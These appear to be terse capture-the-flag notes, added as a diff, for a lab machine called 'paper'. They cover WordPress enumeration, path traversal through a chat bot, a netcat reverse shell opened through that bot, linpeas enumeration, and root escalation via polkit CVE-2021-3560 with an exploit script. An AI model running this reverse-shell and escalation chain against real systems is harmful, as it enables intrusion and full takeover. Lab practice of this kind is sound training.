@@ -1,0 +1,27 @@
+FUZZ: office.paper
+--> Wordpress v.5.3.2: http://wordpress.local/?static=1
+--> http://chat.office.paper/register/8qozr226AhkCHZdyY
+
+General Chat: recyclops --> DM
+
+user:
+bot: list ../hubot/scripts/run.js
+$ nc -lvnp 4554
+bot: run nc -e /bin/bash 10.10.10.10 4554
+→ linpeas:
+user:
+pass:
+→ ssh
+
+root:
+$ upload linpeas via Python-HTTP-Server
+linpeas:
+Service: polkit
+--> CVE-2021-3560
+
+$ upload exploit.sh via Python-HTTP-Server
+$ ./exploit.sh -u=name -p=pass
+$ su name
+pwd: pass
+$ sudo bash
+#root
